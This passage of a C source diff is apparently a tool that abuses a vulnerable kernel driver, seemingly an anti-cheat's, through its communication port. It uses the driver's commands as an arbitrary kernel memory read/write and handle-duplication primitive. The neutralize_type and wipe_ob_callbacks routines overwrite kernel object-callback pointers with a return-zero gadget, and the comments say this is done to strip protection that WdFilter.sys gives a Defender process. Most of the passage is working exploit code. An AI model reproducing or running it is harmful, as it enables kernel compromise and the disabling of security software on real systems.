+}
+
+/* Delete the service entry.  Used by the unload path and to clean up after a
+ * load that failed before anything was running. */
+
+static int delete_service(const char *service)
+{
+    SC_HANDLE scm, svc;
+    int rc = 1;
+
+    scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_CONNECT);
+    if (!scm) {
+        printf("  [-] OpenSCManager failed: %lu (run elevated)\n", GetLastError());
+        return 1;
+    }
+
+    svc = OpenServiceA(scm, service, DELETE);
+    if (svc) {
+        if (DeleteService(svc)) {
+            printf("  [+] service deleted\n");
+            rc = 0;
+        } else if (GetLastError() == ERROR_SERVICE_MARKED_FOR_DELETE) {
+            printf("  [*] service already marked for deletion "
+                   "(removed on reboot, or once the driver unloads)\n");
+            rc = 0;
+        } else {
+            printf("  [-] DeleteService failed: %lu\n", GetLastError());
+        }
+        CloseServiceHandle(svc);
+    } else if (GetLastError() == ERROR_SERVICE_DOES_NOT_EXIST) {
+        printf("  [*] no such service -- already clean\n");
+        rc = 0;
+    } else {
+        printf("  [-] OpenService failed: %lu\n", GetLastError());
+    }
+
+    CloseServiceHandle(scm);
+    return rc;
+}
+
+/* -------------------------------------------------------------- shutdown
+ *
+ * FilterUnload, then always delete the service entry.  The FilterUnload
+ * status is reported but does not gate the delete -- a driver that never
+ * loaded still leaves a service behind, and that is exactly the state you
+ * want cleaned up. */
+
+static int cmd_unload(const char *service)
+{
+    LPWSTR wsvc;
+    HRESULT hr = E_FAIL;
+    int tries;
+
+    printf("[*] unload\n");
+    printf("  service  : %s\n", service);
+
+    enable_privilege("SeLoadDriverPrivilege");
+
+    wsvc = to_wide(service);
+    if (!wsvc) return 1;
+
+    /* If the session was just closed, the driver's watchdog still has
+     * DriverObject->DriverUnload = NULL, so FilterUnload can be refused for
+     * up to the 30 s inactivity window.  Retry across it: the watchdog
+     * restores DriverUnload and then unloads (deleting its own service key
+     * and image), whichever happens first. */
+    for (tries = 0; tries < 40; tries++) {
+        hr = FilterUnload(wsvc);
+        if (SUCCEEDED(hr))
+            break;
+        if (tries == 0)
+            printf("  [*] FilterUnload 0x%08lX -- DriverUnload is still NULL\n"
+                   "      after the session close; waiting for the watchdog\n"
+                   "      (~30 s) to re-arm it\n", (unsigned long)hr);
+        Sleep(1000);
+    }
+    if (SUCCEEDED(hr))
+        printf("  [+] FilterUnload OK\n");
+    else
+        printf("  [!] FilterUnload still refused; the driver's own watchdog\n"
+               "      unloads it\n");
+    free(wsvc);
+
+    return delete_service(service);
+}
+
+/* -------------------------------------------------------------- subcommand:
+ *                                                                  connect  */
+
+static HRESULT try_connect(const struct connect_opts *o, uint64_t image_hash,
+                           int local, HANDLE *out_port)
+{
+    uint8_t  ctx[1 + 4 + 9 + 4 + 8 + 8 + 1 + 256];
+    struct ctx_opts co;
+    size_t   n;
+    char     portbuf[320];
+    LPWSTR   wport;
+    HRESULT  hr;
+    uint64_t ts;
+
+    ts = filetime_now(local);
+    ts -= (uint64_t)o->skew_ms * 10000ULL;   /* ms -> 100ns, bias into the past */
+
+    co.tag         = o->tag;
+    co.timestamp   = ts;
+    co.image_hash  = image_hash;
+    co.key         = o->key;
+    co.with_header = o->with_header;
+
+    n = build_connect_ctx(ctx, sizeof(ctx), &co);
+    if (!n) {
+        printf("  [-] context build failed (key too long?)\n");
+        return E_INVALIDARG;
+    }
+
+    if (o->port) snprintf(portbuf, sizeof(portbuf), "%s", o->port);
+    else         snprintf(portbuf, sizeof(portbuf), "\\%s", o->service);
+
+    printf("  [*] attempt: timestamp=%s 0x%016llX  size=%zu  port=\"%s\"\n",
+           local ? "local" : "utc  ", (unsigned long long)ts, n, portbuf);
+
+    if (!o->quiet_ctx) {
+        printf("  connect context:\n");
+        hexdump(ctx, n);
+    }
+
+    wport = to_wide(portbuf);
+    if (!wport) return E_OUTOFMEMORY;
+
+    *out_port = INVALID_HANDLE_VALUE;
+    hr = FilterConnectCommunicationPort(wport, 0, ctx, (WORD)n, NULL, out_port);
+    free(wport);
+
+    report_hresult("FilterConnectCommunicationPort", hr);
+    return hr;
+}
+
+/* ============================================================ kernel write
+ *
+ * cmd 7 / cmd 8 (Ac_Cmd07_ReadVirtualMemory @ 0x1400C2BD0,
+ * Ac_Cmd08_WriteVirtualMemory @ 0x1400C4460) are an arbitrary kernel virtual
+ * read/write primitive:
+ *
+ *   arg0   process handle   -> ObReferenceObjectByHandle(arg0, GENERIC_ALL,
+ *                              PsProcessType, AccessMode = KernelMode) --
+ *                              the handle's granted mask is never consulted
+ *   arg1   address           source (read) / destination (write)
+ *   arg2   user buffer       destination (read) / source (write)
+ *   arg3   length
+ *   arg4   optional u64 out  bytes transferred
+ *   arg5   NTSTATUS out      (Ac_Args_WriteStatusAtIndex(a1, 5))
+ *
+ * Ac_Read/Write_SelectPath splits on MmHighestUserAddress: a kernel address is
+ * copied in the current context by Ac_Read/Write_KernelAddress, which chunks an
+ * MmCopyVirtualMemory(..., PreviousMode = KernelMode) copy (falling back to
+ * PID 4 and then csrss).  The handle therefore only has to reference *some*
+ * process; which one, and with what access, does not matter.
+ *
+ * cmd 9 (Ac_Cmd09_DuplicateHandle @ 0x1400BC980) is ObDuplicateObject with
+ * PreviousMode = KernelMode:
+ *
+ *   arg0   PHANDLE out      arg1 source process handle
+ *   arg2   source handle    arg3 DesiredAccess (u32)
+ *   arg4   target process handle            arg5 NTSTATUS out
+ *
+ * cmd 11 (Ac_Cmd11_ProbeMemory @ 0x1400CA040) with class < 500 is a raw
+ * ZwQuerySystemInformation passthrough:
+ *
+ *   arg0 class   arg1 user buffer   arg2 (unused)   arg3 PULONG out   arg4 len
+ */
+#define CMD_OPENPROCESS 0
+#define CMD_READVM      7
+#define CMD_WRITEVM     8
+#define CMD_DUPHANDLE   9
+#define CMD_SYSQUERY    11
+
+#ifndef ARRAYSIZE
+#define ARRAYSIZE(a) (sizeof(a) / sizeof((a)[0]))
+#endif
+
+typedef LONG (WINAPI *PFN_NtQuerySystemInformation)(ULONG, PVOID, ULONG, PULONG);
+typedef LONG (WINAPI *PFN_NtQueryObject)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+
+/* Grant access actually carried by a live handle (public form of
+ * NtQueryObject(ObjectBasicInformation)). */
+typedef struct {
+    ULONG Attributes;
+    ULONG GrantedAccess;
+    ULONG HandleCount;
+    ULONG PointerCount;
+    ULONG Reserved[10];
+} OBJ_BASIC_INFO;
+
+static ULONG handle_granted_access(HANDLE h)
+{
+    static PFN_NtQueryObject pNtQueryObject = NULL;
+    OBJ_BASIC_INFO bi;
+    ULONG len = 0;
+
+    if (!pNtQueryObject) {
+        HMODULE nt = GetModuleHandleA("ntdll.dll");
+        pNtQueryObject = nt ? (PFN_NtQueryObject)
+            (void *)GetProcAddress(nt, "NtQueryObject") : NULL;
+        if (!pNtQueryObject)
+            return 0;
+    }
+    memset(&bi, 0, sizeof(bi));
+    if (pNtQueryObject(h, 0 /* ObjectBasicInformation */, &bi, sizeof(bi), &len) != 0)
+        return 0;
+    return bi.GrantedAccess;
+}
+
+/* --------------------------------------------------------------- cmd 7 / 8 */
+
+static HRESULT ac_vm_io(const struct driver_session *sess, uint32_t cmd,
+                        HANDLE hproc, uint64_t addr, void *buf, uint32_t len,
+                        uint64_t *out_xfer, uint32_t *out_status)
+{
+    uint64_t args[6];
+    uint64_t xfer = 0;          /* the driver stores a QWORD here */
+    uint32_t status = 0xFFFFFFFFu;
+    HRESULT  hr;
+
+    args[0] = (uint64_t)(uintptr_t)hproc;
+    args[1] = addr;
+    args[2] = (uint64_t)(uintptr_t)buf;
+    args[3] = (uint64_t)len;
+    args[4] = (uint64_t)(uintptr_t)&xfer;
+    args[5] = (uint64_t)(uintptr_t)&status;
+
+    hr = send_command(sess->port, sess->key_string, cmd, args, 6,
+                      sess->skew_ms, 0);
+
+    if (out_xfer)   *out_xfer   = xfer;
+    if (out_status) *out_status = status;
+    return hr;
+}
+
+/* Read len bytes from a kernel (or target-process) virtual address.
+ * Returns the number of bytes that actually came back. */
+static uint64_t kread(const struct driver_session *sess, HANDLE hio,
+                      uint64_t addr, void *buf, uint32_t len, int quiet)
+{
+    uint64_t xfer = 0;
+    uint32_t status = 0;
+    HRESULT  hr = ac_vm_io(sess, CMD_READVM, hio, addr, buf, len, &xfer, &status);
+
+    if (FAILED(hr)) {
+        if (!quiet)
+            printf("  [-] cmd 7 hr=0x%08lX\n", (unsigned long)hr);
+        return 0;
+    }
+    if (!xfer && !quiet)
+        printf("  [-] cmd 7 transferred 0 bytes (NTSTATUS 0x%08lX)\n",
+               (unsigned long)status);
+    return xfer;
+}
+
+/* Write len bytes to a kernel (or target-process) virtual address.
+ * Returns 1 only if the driver reported a full transfer and a success status. */
+static int kwrite(const struct driver_session *sess, HANDLE hio, uint64_t addr,
+                  const void *buf, uint32_t len, int quiet)
+{
+    uint64_t xfer = 0;
+    uint32_t status = 0;
+    HRESULT  hr = ac_vm_io(sess, CMD_WRITEVM, hio, addr, (void *)(uintptr_t)buf,
+                           len, &xfer, &status);
+
+    if (FAILED(hr) || xfer != len || status != 0) {
+        if (!quiet)
+            printf("  [-] cmd 8 addr=0x%llX hr=0x%08lX transferred=%llu NTSTATUS 0x%08lX\n",
+                   (unsigned long long)addr, (unsigned long)hr,
+                   (unsigned long long)xfer, (unsigned long)status);
+        return 0;
+    }
+    return 1;
+}
+
+/* ------------------------------------------------------------------ cmd 9 */
+
+static HANDLE ac_dup_handle(struct driver_session *sess, HANDLE hsrc_proc,
+                            uint64_t srchandle, DWORD access, HANDLE htgt_proc,
+                            int verbose)
+{
+    uint64_t args[6];
+    HANDLE   out = NULL;
+    uint32_t status = 0xFFFFFFFFu;
+    HRESULT  hr;
+
+    args[0] = (uint64_t)(uintptr_t)&out;
+    args[1] = (uint64_t)(uintptr_t)hsrc_proc;
+    args[2] = srchandle;
+    args[3] = (uint64_t)access;
+    args[4] = (uint64_t)(uintptr_t)htgt_proc;
+    args[5] = (uint64_t)(uintptr_t)&status;
+
+    hr = send_command(sess->port, sess->key_string, CMD_DUPHANDLE, args, 6,
+                      sess->skew_ms, verbose);
+    if (FAILED(hr)) {
+        printf("  [-] cmd 9 hr=0x%08lX\n", (unsigned long)hr);
+        return NULL;
+    }
+    if (status != 0) {
+        const char *n = ntstatus_name((DWORD)status);
+
+        printf("  [-] cmd 9 NTSTATUS 0x%08lX%s%s\n", (unsigned long)status,
+               n ? "  " : "", n ? n : "");
+        return NULL;
+    }
+    return out;
+}
+
+/* ----------------------------------------------------------------- cmd 11 */
+
+static HRESULT ac_sysquery(struct driver_session *sess, uint32_t klass,
+                           void *buf, uint32_t len, uint32_t *out_len)
+{
+    uint64_t args[5];
+    uint32_t ret = 0;
+    HRESULT  hr;
+
+    args[0] = (uint64_t)klass;
+    args[1] = (uint64_t)(uintptr_t)buf;
+    args[2] = 0;
+    args[3] = (uint64_t)(uintptr_t)&ret;
+    args[4] = (uint64_t)len;
+
+    hr = send_command(sess->port, sess->key_string, CMD_SYSQUERY, args, 5,
+                      sess->skew_ms, 0);
+    if (out_len)
+        *out_len = ret;
+    return hr;
+}
+
+/* ------------------------------------------------------- module resolution
+ *
+ * NtQuerySystemInformation(SystemModuleInformation) gives the loaded kernel
+ * module list with bases -- the only thing needed to turn a static RVA from
+ * the IDB into a live address.  No privilege needed. */
+
+typedef struct {
+    PVOID  Section;
+    PVOID  MappedBase;
+    PVOID  ImageBase;
+    ULONG  ImageSize;
+    ULONG  Flags;
+    USHORT LoadOrderIndex;
+    USHORT InitOrderIndex;
+    USHORT LoadCount;
+    USHORT OffsetToFileName;
+    CHAR   FullPathName[256];
+} SYS_MODULE_ENTRY;
+
+typedef struct {
+    ULONG          NumberOfModules;
+    SYS_MODULE_ENTRY Modules[1];
+} SYS_MODULES;
+
+/* Loaded-module list, cached for the life of the process. */
+static SYS_MODULES *sys_modules(void)
+{
+    static PFN_NtQuerySystemInformation pNtQSI = NULL;
+    static SYS_MODULES *cached = NULL;
+    SYS_MODULES *mods;
+    uint32_t     len = 1u << 20;
+
+    if (cached)
+        return cached;
+    if (!pNtQSI) {
+        HMODULE nt = GetModuleHandleA("ntdll.dll");
+        pNtQSI = nt ? (PFN_NtQuerySystemInformation)
+            (void *)GetProcAddress(nt, "NtQuerySystemInformation") : NULL;
+        if (!pNtQSI)
+            return NULL;
+    }
+
+    mods = (SYS_MODULES *)malloc(len);
+    if (!mods)
+        return NULL;
+
+    for (;;) {
+        ULONG ret = 0;
+        LONG  st  = pNtQSI(11 /* SystemModuleInformation */, mods, len, &ret);
+
+        if (st == 0)
+            break;
+        /* STATUS_INFO_LENGTH_MISMATCH = 0xC0000004 */
+        if ((DWORD)st != 0xC0000004u || len >= (64u << 20)) {
+            printf("  [-] SystemModuleInformation failed: 0x%08lX\n",
+                   (unsigned long)(DWORD)st);
+            free(mods);
+            return NULL;
+        }
+        len *= 2;
+        {
+            SYS_MODULES *n = (SYS_MODULES *)realloc(mods, len);
+            if (!n) { free(mods); return NULL; }
+            mods = n;
+        }
+    }
+    cached = mods;
+    return cached;
+}
+
+static uint64_t kernel_module_base(const char *needle, uint32_t *out_size,
+                                   char *out_path, size_t out_cap)
+{
+    SYS_MODULES *mods = sys_modules();
+    uint64_t     base = 0;
+    uint32_t     i;
+
+    if (!mods)
+        return 0;
+
+    for (i = 0; i < mods->NumberOfModules; i++) {
+        const char *p = mods->Modules[i].FullPathName;
+
+        /* case-insensitive substring test, deliberately crude */
+        if (_strnicmp(p + mods->Modules[i].OffsetToFileName, needle,
+                      strlen(needle)) == 0) {
+            base = (uint64_t)(uintptr_t)mods->Modules[i].ImageBase;
+            if (out_size)
+                *out_size = mods->Modules[i].ImageSize;
+            if (out_path && out_cap)
+                snprintf(out_path, out_cap, "%s", p);
+            break;
+        }
+    }
+    return base;
+}
+
+/* Same, plus the module's base/size, so the caller can test the section. */
+static int module_range_for_addr(uint64_t addr, uint64_t *out_base,
+                                 uint32_t *out_size, char *name, size_t cap)
+{
+    SYS_MODULES *mods = sys_modules();
+    uint32_t     i;
+
+    if (!mods)
+        return 0;
+
+    for (i = 0; i < mods->NumberOfModules; i++) {
+        uint64_t b = (uint64_t)(uintptr_t)mods->Modules[i].ImageBase;
+        uint64_t s = mods->Modules[i].ImageSize;
+
+        if (addr < b || addr >= b + s)
+            continue;
+        if (out_base)
+            *out_base = b;
+        if (out_size)
+            *out_size = (uint32_t)s;
+        if (name && cap)
+            snprintf(name, cap, "%s",
+                     mods->Modules[i].FullPathName +
+                     mods->Modules[i].OffsetToFileName);
+        return 1;
+    }
+    return 0;
+}
+
+/* ================================================== ob callback neutering
+ *
+ * Ac_Resolve_ObRegisterCallbacks is used by sub_1401EAC50, which registers an
+ * OB_CALLBACK_REGISTRATION whose OperationRegistration[] is:
+ *
+ *   [0] { PsProcessType, Operations = 3, Pre = sub_1401F5210, Post = sub_1401F5030 }
+ *   [1] { PsThreadType,  Operations = 3, Pre = sub_1401F5210, Post = sub_1401F5030 }
+ *
+ * Operations = 3 = OB_OPERATION_HANDLE_CREATE | OB_OPERATION_HANDLE_DUPLICATE,
+ * i.e. this driver is able to rewrite handle access masks on create and on
+ * duplicate for its own targets.  It is not, however, the registration that was
+ * stripping a Defender process: neutralising this driver's items alone left the
+ * observed mask (ALL_ACCESS 0x1FFFFF -> 0x1FF7D4, TERMINATE|CREATE_THREAD|
+ * VM_OPERATION|VM_WRITE|SUSPEND_RESUME removed) untouched, and the item walk
+ * then showed a second CREATE|DUPLICATE registration owned by WdFilter.sys.
+ * Both live in the same PsProcessType/PsThreadType CallbackList, so the walk
+ * below reports and neutralises whatever is registered, not just this driver.
+ */
+
+/* Where to point the callbacks instead.  Patching the callback's .text is NOT
+ * an option: cmd 8 lands in Ac_Write_KernelAddress -> Ac_CopyChunk_MmCopyVirtualMemory
+ * (MmCopyVirtualMemory, PreviousMode = KernelMode), which maps the target page
+ * itself -- writing a read-only code page faults in kernel mode and bugchecks
+ * instead of coming back as STATUS_ACCESS_VIOLATION.  The first version of this
+ * wipe did exactly that and took the machine down.
+ *
+ * The kernel keeps its own copy of the registration in pool:
+ *
+ *   _CALLBACK_ENTRY_ITEM { LIST_ENTRY EntryItemList; OB_OPERATION Operations;
+ *                          BOOLEAN Enabled; _CALLBACK_ENTRY *CallbackEntry;
+ *                          POB_PRE_OPERATION_CALLBACK  PreOperation;
+ *                          POB_POST_OPERATION_CALLBACK PostOperation; }
+ *
+ * reachable from PsProcessType / PsThreadType -> _OBJECT_TYPE.CallbackList.
+ * That memory is writable, so the whole job is two 8-byte stores per item: point
+ * PreOperation and PostOperation at a `xor eax, eax; ret` that already exists in
+ * the driver's .text, i.e. return OB_PREOP_SUCCESS (0) without touching
+ * OB_PRE_OPERATION_INFORMATION.  Nothing is written until:
+ *
+ *   - the gadget's three bytes have been read back and the RVA is in a section
+ *     with IMAGE_SCN_MEM_EXECUTE,
+ *   - a pointer found inside the object type leads to a pool block that is a
+ *     list node (neighbours link back, not self-referential) whose Operations
+ *     field is HANDLE_CREATE and/or HANDLE_DUPLICATE and which holds at least
+ *     one pointer into an executable section of a loaded module.
+ *
+ * The list itself is left intact, so ObUnRegisterCallbacks still works on unload.
+ */
+#define OB_GADGET_RVA  0x0B1AC0u   /* 33 C0 C3 in .text, followed by int3 pad */
+
+#define PS_PROCESSTYPE_IAT_RVA  0x28D050u
+#define PS_THREADTYPE_IAT_RVA   0x28D058u
+
+#define OB_ITEM_SCAN_LEN  0x400u   /* _OBJECT_TYPE window scanned for the list */
+#define OB_ITEM_SPAN      0x80u    /* item bytes searched for callback pointers */
+
+static const uint8_t OB_GADGET_BYTES[3] = { 0x33, 0xC0, 0xC3 };  /* xor eax,eax; ret */
+static const uint8_t OB_GADGET_ALT[3]   = { 0x31, 0xC0, 0xC3 };
+
+#ifndef IMAGE_SCN_MEM_EXECUTE
+#define IMAGE_SCN_MEM_EXECUTE 0x20000000u
+#endif
+
+static int is_kernel_ptr(uint64_t v) { return v >= 0xFFFF000000000000ULL; }
+
+static int kpeek16(const struct driver_session *s, HANDLE h, uint64_t a, uint16_t *out)
+{
+    return kread(s, h, a, out, 2, 1) == 2;
+}
+static int kpeek32(const struct driver_session *s, HANDLE h, uint64_t a, uint32_t *out)
+{
+    return kread(s, h, a, out, 4, 1) == 4;
+}
+static int kpeek64(const struct driver_session *s, HANDLE h, uint64_t a, uint64_t *out)
+{
+    return kread(s, h, a, out, 8, 1) == 8;
+}
+
+/* Characteristics of the image section that contains rva (0 = not found).
+ * Also the MZ/PE check on the module base, so a bad base is caught here rather
+ * than by a stray write. */
+static uint32_t pe_section_chars(const struct driver_session *sess, HANDLE hio,
+                                 uint64_t base, uint32_t rva)
+{
+    uint16_t mz = 0, nsec = 0, optsz = 0;
+    uint32_t lfanew = 0, sig = 0;
+    int      i;
+
+    if (!kpeek16(sess, hio, base, &mz) || mz != 0x5A4D)
+        return 0;
+    if (!kpeek32(sess, hio, base + 0x3C, &lfanew) || !lfanew || lfanew > 0x1000)
+        return 0;
+    if (!kpeek32(sess, hio, base + lfanew, &sig) || sig != 0x00004550u)
+        return 0;
+    if (!kpeek16(sess, hio, base + lfanew + 6, &nsec))
+        return 0;
+    if (!kpeek16(sess, hio, base + lfanew + 0x14, &optsz))
+        return 0;
+
+    for (i = 0; i < (int)nsec && i < 96; i++) {
+        uint64_t sh = base + lfanew + 0x18 + optsz + (uint64_t)i * 40;
+        uint32_t va = 0, vs = 0, chars = 0;
+
+        if (!kpeek32(sess, hio, sh + 0x0C, &va))    return 0;
+        if (!kpeek32(sess, hio, sh + 0x08, &vs))    return 0;
+        if (!kpeek32(sess, hio, sh + 0x24, &chars)) return 0;
+        if (!vs)
+            vs = 0x1000;
+        if (rva >= va && rva < va + vs)
+            return chars;
+    }
+    return 0;
+}
+
+/* Neutralise every ob callback item registered for one object type.
+ *
+ * An item is accepted when a pointer inside the object type window leads to a
+ * block whose LIST_ENTRY links back at it, and the block is written only at the
+ * offsets that hold a kernel pointer into a loaded module's image -- i.e. the
+ * PreOperation/PostOperation fields (CallbackEntry is pool, so it never matches).
+ * Each pointer is printed with the owning module, which is what names the
+ * component that was rewriting handle access.  Returns the number of items. */
+static int neutralize_type(const struct driver_session *sess, HANDLE hio,
+                           uint64_t base, uint32_t iat_rva, const char *label,
+                           uint64_t gadget, int list_only)
+{
+    uint64_t pvar = 0, otype = 0, got, i;
+    uint8_t  blob[OB_ITEM_SCAN_LEN];
+    int      items = 0;
+
+    if (!kpeek64(sess, hio, base + iat_rva, &pvar) || !is_kernel_ptr(pvar)) {
+        printf("  [-] %s: no data import at RVA 0x%lX\n", label,
+               (unsigned long)iat_rva);
+        return 0;
+    }
+    if (!kpeek64(sess, hio, pvar, &otype) || !is_kernel_ptr(otype)) {
+        printf("  [-] %s: the slot does not hold an object type\n", label);
+        return 0;
+    }
+    printf("  [*] %s: data import 0x%llX -> _OBJECT_TYPE 0x%llX\n", label,
+           (unsigned long long)pvar, (unsigned long long)otype);
+
+    /* _OBJECT_TYPE.Name is a UNICODE_STRING at +0x10 -- print it, it is
+     * independent evidence that this is the object type we asked for. */
+    {
+        uint16_t len = 0, maxlen = 0;
+        uint64_t nbuf = 0;
+
+        if (kpeek16(sess, hio, otype + 0x10, &len) &&
+            kpeek16(sess, hio, otype + 0x12, &maxlen) &&
+            kpeek64(sess, hio, otype + 0x18, &nbuf) &&
+            len > 1 && len <= 64 && is_kernel_ptr(nbuf)) {
+            uint8_t raw[64];
+            char    name[33];
+            uint64_t n = kread(sess, hio, nbuf, raw, len, 1);
+
+            n /= 2;
+            if (n > 32)
+                n = 32;
+            for (i = 0; i < n; i++)
+                name[i] = (char)raw[i * 2];
+            name[n] = '\0';
+            printf("      name: \"%s\" (Length %u)\n", name, len);
+        }
+    }
+
+    memset(blob, 0, sizeof(blob));
+    got = kread(sess, hio, otype, blob, sizeof(blob), 0);
+    if (got < 0x80) {
+        printf("  [-] %s: cannot read the object type (got %llu)\n", label,
+               (unsigned long long)got);
+        return 0;
+    }
+
+    for (i = 0; i + 8 <= got; i += 8) {
+        uint64_t cand = rd64(blob + i);
+        uint8_t  item[0x100];
+        uint64_t igot, j, flink, blink, back;
+        uint64_t cb[8];
+        uint32_t off[8];
+        char     owner[8][64];
+        uint32_t ops;
+        int      ncb = 0, k;
+
+        if (!is_kernel_ptr(cand))
+            continue;
+        /* Never the object type itself: its TypeList head sits at +0x00 and
+         * its neighbours link back at it exactly like a list node. */
+        if (cand >= otype && cand < otype + got)
+            continue;
+
+        memset(item, 0, sizeof(item));
+        igot = kread(sess, hio, cand, item, sizeof(item), 1);
+        if (igot < 0x40)
+            continue;
+
+        /* OB_OPERATION must be HANDLE_CREATE and/or HANDLE_DUPLICATE.  Every
+         * real item in these lists has 1, 2 or 3; the object-type fields and
+         * list heads that also happen to point at a module have junk here
+         * (0x0010000E, 0x000E000C, 0x00140012 were observed). */
+        ops = rd32(item + 0x10);
+        if (!ops || (ops & ~3u))
+            continue;
+
+        /* A head is self-referential when its list is empty, and a head's
+         * neighbours link back at it just like an item's -- so a self-pointer
+         * means "not an item". */
+        flink = rd64(item);
+        blink = rd64(item + 8);
+        if (!is_kernel_ptr(flink) || !is_kernel_ptr(blink))
+            continue;
+        if (flink == cand || blink == cand)
+            continue;
+
+        /* Only fields past the LIST_ENTRY/Operations header can hold a
+         * callback, and it has to be inside that module's executable section. */
+        memset(cb, 0, sizeof(cb));
+        memset(off, 0, sizeof(off));
+        memset(owner, 0, sizeof(owner));
+        for (j = 0x18; j + 8 <= igot && j < OB_ITEM_SPAN && ncb < 8; j += 8) {
+            uint64_t v = rd64(item + j);
+            uint64_t mb = 0;
+            uint32_t ms = 0;
+            char     mod[64];
+
+            if (!is_kernel_ptr(v))
+                continue;
+            if (!module_range_for_addr(v, &mb, &ms, mod, sizeof(mod)))
+                continue;
+            if (!(pe_section_chars(sess, hio, mb, (uint32_t)(v - mb)) &
+                  IMAGE_SCN_MEM_EXECUTE))
+                continue;
+            cb[ncb]    = v;
+            off[ncb]   = (uint32_t)j;
+            snprintf(owner[ncb], sizeof(owner[0]), "%s", mod);
+            ncb++;
+        }
+        if (!ncb)
+            continue;
+
+        /* the neighbours must link back at this block */
+        if (!kpeek64(sess, hio, flink + 8, &back) || back != cand)
+            continue;
+        if (!kpeek64(sess, hio, blink, &back) || back != cand)
+            continue;
+
+        printf("  [*] %s: callback item 0x%llX (found at object-type +0x%llX)\n"
+               "      Operations=0x%08lX Enabled@0x14=%u\n",
+               label, (unsigned long long)cand, (unsigned long long)i,
+               (unsigned long)rd32(item + 0x10), (unsigned)item[0x14]);
+        for (k = 0; k < ncb; k++)
+            printf("      +0x%lX -> 0x%llX  (%s)\n", (unsigned long)off[k],
+                   (unsigned long long)cb[k], owner[k]);
+        items++;
+
+        if (list_only)
+            continue;
+
+        for (k = 0; k < ncb; k++) {
+            if (kpeek64(sess, hio, cand + off[k], &back) && back == gadget) {
+                printf("      +0x%lX already neutralised\n",
+                       (unsigned long)off[k]);
+                continue;
+            }
+            if (!kwrite(sess, hio, cand + off[k], &gadget, 8, 0)) {
+                printf("  [-] cannot write +0x%lX\n", (unsigned long)off[k]);
+                continue;
+            }
+            if (!kpeek64(sess, hio, cand + off[k], &back) || back != gadget) {
+                printf("  [-] read-back mismatch at +0x%lX\n",
+                       (unsigned long)off[k]);
+                continue;
+            }
+            printf("      [+] +0x%lX -> 0x%llX (xor eax,eax; ret)\n",
+                   (unsigned long)off[k], (unsigned long long)gadget);
+        }
+    }
+
+    if (!items) {
+        printf("  [-] %s: no callback item found in the object type\n", label);
+        printf("      _OBJECT_TYPE 0x%llX (read %llu bytes)\n",
+               (unsigned long long)otype, (unsigned long long)got);
+    }
+    return items;
+}
+
+static int wipe_ob_callbacks(const struct driver_session *sess, uint64_t base,
+                             uint32_t size, HANDLE hio, int list_only)
+{
+    uint64_t gadget  = base + OB_GADGET_RVA;
+    uint8_t  buf[4];
+    uint32_t chars;
+    int      n = 0;
+
+    printf("  [*] driver base 0x%llX (size 0x%lX)\n",
+           (unsigned long long)base, (unsigned long)size);
+    if (!size) {
+        printf("  [-] module size unknown\n");
+        return 0;
+    }
+
+    memset(buf, 0, sizeof(buf));
+    if (kread(sess, hio, gadget, buf, 3, 0) != 3) {
+        printf("  [-] cannot read the gadget at 0x%llX\n",
+               (unsigned long long)gadget);
+        return 0;
+    }
+    if (memcmp(buf, OB_GADGET_BYTES, 3) != 0 &&
+        memcmp(buf, OB_GADGET_ALT, 3) != 0) {
+        printf("  [-] 0x%llX is not xor eax,eax; ret (%02X %02X %02X)\n",
+               (unsigned long long)gadget, buf[0], buf[1], buf[2]);
+        return 0;
+    }
+    chars = pe_section_chars(sess, hio, base, OB_GADGET_RVA);
+    if (!(chars & IMAGE_SCN_MEM_EXECUTE)) {
+        printf("  [-] RVA 0x%lX is not executable (chars 0x%08lX)\n",
+               (unsigned long)OB_GADGET_RVA, (unsigned long)chars);
+        return 0;
+    }
+    printf("  [*] gadget 0x%llX = %02X %02X %02X (xor eax,eax; ret)\n",
+           (unsigned long long)gadget, buf[0], buf[1], buf[2]);
+
+    n += neutralize_type(sess, hio, base, PS_PROCESSTYPE_IAT_RVA, "Process",
+                         gadget, list_only);
+    n += neutralize_type(sess, hio, base, PS_THREADTYPE_IAT_RVA, "Thread",
+                         gadget, list_only);
+    return n;
+}
+
+/* ---------------------------------------------------------- handle table
+ *
+ * SystemExtendedHandleInformation (class 0x40), 40-byte entries:
+ * { Object, UniqueProcessId, HandleValue, GrantedAccess, BackTraceIndex,
+ *   ObjectTypeIndex, HandleAttributes, Reserved }.  The Object field is the
+ * object pointer, so one entry for a handle we hold gives us the target's
+ * _EPROCESS without any kernel read. */
+typedef struct {
+    uint64_t object;
+    uint64_t pid;
+    uint64_t handle;
+    uint32_t granted;
+    uint16_t bt_index;
+    uint16_t type_index;
+    uint32_t attributes;
+    uint32_t reserved;
+} SYS_HANDLE_ENTRY;
+
+typedef struct {
+    uint64_t        count;
+    uint64_t        reserved;
+    SYS_HANDLE_ENTRY entries[1];
+} SYS_HANDLE_INFO;
+
+/* SystemExtendedHandleInformation (class 0x40), 40-byte entries.
+ *
+ * Tried in user mode first with SeDebugPrivilege held, which needs no driver
+ * call at all; the driver's cmd 11 passthrough is the fallback (it reaches
+ * ZwQuerySystemInformation in whatever mode the message thread has).  The
+ * earlier 32 MB request came back 0x80070018 through the port, so the fallback
+ * asks for 4 MB and grows on STATUS_INFO_LENGTH_MISMATCH. */
+static int handles_via_user_mode(SYS_HANDLE_INFO *info, uint32_t len)
+{
+    static PFN_NtQuerySystemInformation pNtQSI = NULL;
+    ULONG ret = 0;
+    LONG  st;
+
+    if (!pNtQSI) {
+        HMODULE nt = GetModuleHandleA("ntdll.dll");
+
+        pNtQSI = nt ? (PFN_NtQuerySystemInformation)
+            (void *)GetProcAddress(nt, "NtQuerySystemInformation") : NULL;
+        if (!pNtQSI)
+            return 0;
+    }
+    st = pNtQSI(0x40u, info, len, &ret);
+    if (st != 0) {
+        printf("  [-] NtQuerySystemInformation(0x40) in user mode: 0x%08lX\n",
+               (unsigned long)(DWORD)st);
+        return 0;
+    }
+    return 1;
+}
+
+static SYS_HANDLE_INFO *dump_handles(const struct driver_session *sess)
+{
+    uint32_t len = 4u << 20;
+    SYS_HANDLE_INFO *info;
+    uint32_t ret = 0;
+    int      via_driver = 0;
+
+    info = (SYS_HANDLE_INFO *)malloc(len);
+    if (!info)
+        return NULL;
+
+    if (!handles_via_user_mode(info, len)) {
+        HRESULT hr;
+
+        free(info);
+        via_driver = 1;
+        info = (SYS_HANDLE_INFO *)malloc(len);
+        if (!info)
+            return NULL;
+        hr = ac_sysquery((struct driver_session *)sess, 0x40u, info, len, &ret);
+        if (FAILED(hr)) {
